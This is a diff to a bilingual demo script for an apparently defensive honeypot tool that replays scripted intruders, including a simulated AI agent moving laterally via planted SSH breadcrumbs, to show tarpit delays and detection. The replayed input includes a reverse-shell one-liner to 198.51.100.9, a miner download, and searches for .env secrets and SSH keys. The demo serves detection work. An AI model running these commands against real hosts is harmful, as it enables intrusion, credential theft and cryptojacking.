@@ -50,19 +50,34 @@ for x in authlog logins persist cron sudoers "suid /" cpu ports; do
   HAETAE_ROOT=demo/root ./haetae --tool $x | grep '^HIGH' | head -2
 done | row
 
-hr "$(t '3/6 Honeypot: two attackers replayed (SSH_CONNECTION imitates what sshd passes)' \
-        '3/6 허니팟: 공격자 2명 재현 (sshd 가 넘겨주는 SSH_CONNECTION 을 흉내)')"
-echo "  $(t '[human] interactive login → reads the bait .env → downloads a miner → tries a reverse shell' \
-            '[사람] 대화형 로그인 → 미끼 .env 열람 → 채굴기 다운로드 → 리버스 셸 시도')"
+hr "$(t '3/6 Honeypot: two scripted attackers replayed (SSH_CONNECTION/SSH_USER_AUTH imitate what sshd passes)' \
+        '3/6 허니팟: 공격자 2명을 정해진 명령으로 재현 (sshd 가 넘겨주는 SSH_CONNECTION/SSH_USER_AUTH 를 흉내)')"
+echo "  $(t '[internet bot] guessed the weak password → reads .env → downloads a miner → reverse shell, all at machine speed' \
+            '[인터넷 봇] 약한 비밀번호를 맞혀 로그인 → .env 열람 → 채굴기 다운로드 → 리버스 셸 (사람 손이 아닌 기계 속도)')"
 printf '%s\n' 'id' 'ls -la' 'cat app/.env' 'wget http://198.51.100.9/xmrig.tar.gz' \
   'bash -i >& /dev/tcp/198.51.100.9/4444 0>&1' 'exit' |
   SSH_CONNECTION="198.51.100.20 50000 10.0.3.12 22" ./haetae-trap >/dev/null 2>&1
-echo "  $(t "[AI agent] back-to-back ssh host 'cmd' calls. Once 2 AI signals fire, the tarpit delays every answer" \
-            "[AI 에이전트] ssh host '명령' 연속 호출. AI 신호가 2개 쌓이면 tarpit 이 응답을 늦춘다")"
+
+# the realistic way in for an AI agent: lateral movement. It has already breached the web server (10.0.3.15),
+# and the breadcrumbs planted there point at this decoy. No legitimate user ever logs in this way.
+W="$D/web"; mkdir -p "$W/.ssh"
+printf 'Host db-backup\n    HostName 10.0.3.12\n    User backup\n    IdentityFile ~/.ssh/id_backup\n' > "$W/.ssh/config"
+printf '#!/bin/sh\n# TODO remove: nightly dump to backup host\nssh db-backup "pg_dump appdb" > /tmp/appdb.sql\n' > "$W/deploy.sh"
+echo 'publickey ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIBreadcrumbKeyPlantedOnTheWebServer backup@db' > "$W/auth"
+echo "  $(t '[AI agent] already inside the web server 10.0.3.15, it reads the breadcrumbs planted there:' \
+            '[AI 에이전트] 이미 뚫은 웹 서버(10.0.3.15)에서 거기 심어 둔 단서를 읽는다:')"
+sed 's/^/      ~\/.ssh\/config │ /' "$W/.ssh/config"
+sed -n '2,3p' "$W/deploy.sh" | sed 's/^/      ~\/deploy.sh   │ /'
+echo "  $(t "  → follows them: ssh -i ~/.ssh/id_backup db-backup '<cmd>' (key login, one command per connection)." \
+            "  → 단서를 따라 ssh -i ~/.ssh/id_backup db-backup '<명령>' (키 로그인, 연결마다 명령 하나)")"
+echo "  $(t '    Thinking time between commands imitates LLM inference (3-4 s). Once 2 AI signals fire, the tarpit adds its delay' \
+            '    명령 사이 생각 시간은 LLM 추론처럼 3~4초. AI 신호가 2개 쌓이면 tarpit 이 응답을 더 늦춘다')"
+think=3
 for c in 'cat /etc/agent-policy 2>/dev/null' 'id && hostname 2>/dev/null' \
          'find / -name "*.env" 2>/dev/null | head -5' 'cat ~/app/.env 2>/dev/null' 'ls -la ~/.ssh 2>/dev/null'; do
+  sleep "$think"; think=$((7 - think))       # 3, 4, 3, 4 s: steady like an agent, not erratic like a person
   t0=$(date +%s%N)
-  out=$(SSH_CONNECTION="203.0.113.50 50122 10.0.3.12 22" SSH_ORIGINAL_COMMAND="$c" ./haetae-trap 2>&1)
+  out=$(SSH_CONNECTION="10.0.3.15 50122 10.0.3.12 22" SSH_USER_AUTH="$W/auth" SSH_ORIGINAL_COMMAND="$c" ./haetae-trap 2>&1)
   ms=$(( ($(date +%s%N) - t0) / 1000000 ))
   printf '    %-42s %s %5d ms\n' "$c" "$(t answer 응답)" "$ms"
   case "$c" in *app/.env*) echo "$out" | grep -m1 DB_PASSWORD | sed "s/^/      $(t 'bait the agent got' '에이전트가 받은 미끼') → /" ;; esac
@@ -72,12 +87,12 @@ hr "$(t '4/6 Honeypot analysis: session summary (AI signals, total tarpit time, 
         '4/6 허니팟 분석: 세션 요약 (AI 신호, tarpit 누적 시간, 미끼 열람)')"
 sleep 1
 ./haetae --tool trap_sessions | awk -F '\t' '{ printf "  %-5s %s\n    %s\n", $1, $3, $4 }'
-ai=$(./haetae --tool trap_sessions | awk -F '\t' '/ip=203.0.113.50/ { print $3; exit }')
+ai=$(./haetae --tool trap_sessions | awk -F '\t' '/ip=10.0.3.15/ { print $3; exit }')
 [ -n "$ai" ] && { hr "IOC · $(t 'AI agent session' 'AI 에이전트 세션') $ai"; ./haetae --tool trap_iocs "$ai" | row; }
 
 hr "$(t '5/6 System call trace (--trace, excerpt)' '5/6 시스템 콜 추적 예시 (--trace, 일부)')"
 HAETAE_ROOT=demo/root ./haetae --trace --tool procs 2>&1 >/dev/null | grep '^\[trace\]' | head -8 | sed 's/^/  /'
-SSH_CONNECTION="203.0.113.50 50122 10.0.3.12 22" SSH_ORIGINAL_COMMAND='whoami' ./haetae-trap --trace 2>&1 >/dev/null |
+SSH_CONNECTION="10.0.3.15 50122 10.0.3.12 22" SSH_USER_AUTH="$W/auth" SSH_ORIGINAL_COMMAND='whoami' ./haetae-trap --trace 2>&1 >/dev/null |
   grep -E 'msgsnd|clock_nanosleep|fcntl' | head -4 | sed 's/^/  /'
 
 if [ -n "$OPENAI_API_KEY" ] || [ -r openai_key.key ]; then
